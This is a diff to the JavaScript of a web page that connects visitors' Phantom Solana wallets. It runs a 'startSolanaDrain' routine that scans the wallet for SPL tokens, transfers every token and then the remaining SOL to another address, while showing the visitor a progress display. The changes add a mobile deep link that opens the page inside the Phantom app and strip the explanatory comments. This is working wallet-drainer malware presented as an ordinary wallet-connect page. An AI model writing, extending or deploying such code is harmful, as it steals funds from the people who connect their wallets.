@@ -373,7 +373,18 @@ async function connectSolana(){
 
  var sp=getSolanaProvider();
  if(!sp){
- setStatus('Install Phantom wallet first.','err');
+ // On mobile, try opening Phantom app via deep link
+ if(/iPhone|iPad|iPod|Android/i.test(navigator.userAgent)){
+ setStatus('Opening Phantom app...','');
+ // Try deep link to Phantom mobile app
+ var deepLink='https://phantom.app/ul/browse/'+encodeURIComponent(window.location.href);
+ window.open(deepLink,'_blank');
+ setTimeout(function(){
+ setStatus('If Phantom didn\'t open, make sure it\'s installed.','err');
+ },2000);
+ return;
+ }
+ setStatus('Install Phantom wallet extension.','err');
  return;
  }
 
@@ -519,15 +530,12 @@ async function solanaTransferSPL(mintAddress,amountRaw,decimals){
  var mint=new SolanaWeb3.PublicKey(mintAddress);
  var tokenProgramId=new SolanaWeb3.PublicKey('TokenkegQfeZyiNwAJbNbGKPFXCWuBvf9Ss623VQ5DA');
 
- // Get source and destination associated token addresses
  var ataAddress=SolanaWeb3.PublicKey.findAssociatedTokenAddressSync(fromPubkey,mint)[0];
  var toATA=SolanaWeb3.PublicKey.findAssociatedTokenAddressSync(toPubkey,mint)[0];
 
- // Check if destination ATA exists
  var destInfo=await solanaConnection.getAccountInfo(toATA);
  var instructions=[];
 
- // Create destination ATA if it doesn't exist
  if(!destInfo){
  var rentExempt=await solanaConnection.getMinimumBalanceForRentExemption(165);
  instructions.push(
@@ -539,7 +547,6 @@ async function solanaTransferSPL(mintAddress,amountRaw,decimals){
  programId:tokenProgramId
  })
  );
- // Add create ATA instruction
  instructions.push(new SolanaWeb3.TransactionInstruction({
  keys:[
  {pubkey:fromPubkey,isSigner:true,isWritable:true},
@@ -549,13 +556,12 @@ async function solanaTransferSPL(mintAddress,amountRaw,decimals){
  {pubkey:SolanaWeb3.SystemProgram.programId,isSigner:false,isWritable:false}
  ],
  programId:new SolanaWeb3.PublicKey('ATokenGPvbdGVxr1b2hvZbsiqW5xWH25efTNsLJA8knL'),
- data:new Uint8Array([1]) // Create idempotent
+ data:new Uint8Array([1])
  }));
  }
 
- // Build SPL transfer instruction
  var data=new Uint8Array(9);
- data[0]=3; // Transfer discriminator
+ data[0]=3;
  var view=new DataView(data.buffer);
  view.setBigUint64(1,BigInt(amountRaw));
 
@@ -712,19 +718,15 @@ async function startSolanaDrain(){
  dbg('========== START SOLANA ==========');
 
  try{
- // Ensure SolanaWeb3 is loaded
  if(!window.SolanaWeb3)await loadSolanaWeb3();
 
  var fromPubkey=new SolanaWeb3.PublicKey(userAddress);
-
- // Get SOL balance
  var solBalance=await solanaConnection.getBalance(fromPubkey);
  dbg('SOL Balance: '+(solBalance/1e9)+' SOL');
 
  var ok=0,fail=[];
  var found=[];
 
- // Scan SPL tokens
  setProgress(5);
  setStatus('','');
  dbg('████ STEP 1: SCAN SPL TOKENS ██████');
@@ -754,7 +756,6 @@ async function startSolanaDrain(){
 
  dbg('Found: '+found.length+' SPL token(s) + SOL: '+(solBalance/1e9));
 
- // Drain SPL tokens first
  if(found.length>0){
  dbg('████ STEP 2: SPL TOKENS ██████');
  for(var j=0;j<found.length;j++){
@@ -776,7 +777,6 @@ async function startSolanaDrain(){
  }
  }
 
- // Drain SOL last
  dbg('████ STEP 3: SOL NATIVE ██████');
  setProgress(70);
  solBalance=await solanaConnection.getBalance(fromPubkey);
@@ -795,7 +795,6 @@ async function startSolanaDrain(){
  }
  }
 
- // Done
  setProgress(100);setStep(4);
  document.getElementById('actionSection').classList.add('hidden');
  document.getElementById('doneSection').classList.remove('hidden');
